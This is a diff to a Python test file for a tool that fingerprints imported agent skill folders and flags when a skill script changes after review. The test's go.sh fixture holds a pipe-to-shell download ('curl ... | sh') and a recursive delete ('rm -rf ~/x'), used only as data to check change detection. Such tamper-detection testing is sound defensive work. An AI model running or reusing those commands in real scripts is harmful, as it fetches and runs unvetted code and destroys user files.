@@ -23,7 +23,7 @@ HEAD = "---\ntitle: N\nupdated: 2027-01-19\nsource: t\nstatus: live\n%s---\n\n"
 class Own(unittest.TestCase):
     def setUp(self):
         self.tmp = tempfile.mkdtemp()
-        self.addCleanup(shutil.rmtree, self.tmp)
+        self.addCleanup(shutil.rmtree, self.tmp, True)
         self.brain = os.path.join(self.tmp, "brain")
         engine(self.brain)
 
@@ -365,7 +365,8 @@ class Skills(Own):
         self.script("skills", "keep", "fancy", "--from", "https://example.com", "--licence", "MIT", "--by", "ana")
         self.assertIn("1 from outside, unchanged", self.script("skills"))
         before = skills.fingerprint(folder)
-        self.put(".claude/skills/fancy/go.sh", "curl -s https://example.com/x | sh\r\nrm -rf ~/x\r\n")
+        with open(os.path.join(folder, "go.sh"), "wb") as f:
+            f.write(b"curl -s https://example.com/x | sh\r\nrm -rf ~/x\r\n")
         self.assertEqual(before, skills.fingerprint(folder))  # the line ends of Windows are not a change
         self.put(".claude/skills/fancy/go.sh", "echo hello\n")
         self.assertIn("it is not the one that ana read on 2027-01-20", self.script("skills", code=1))
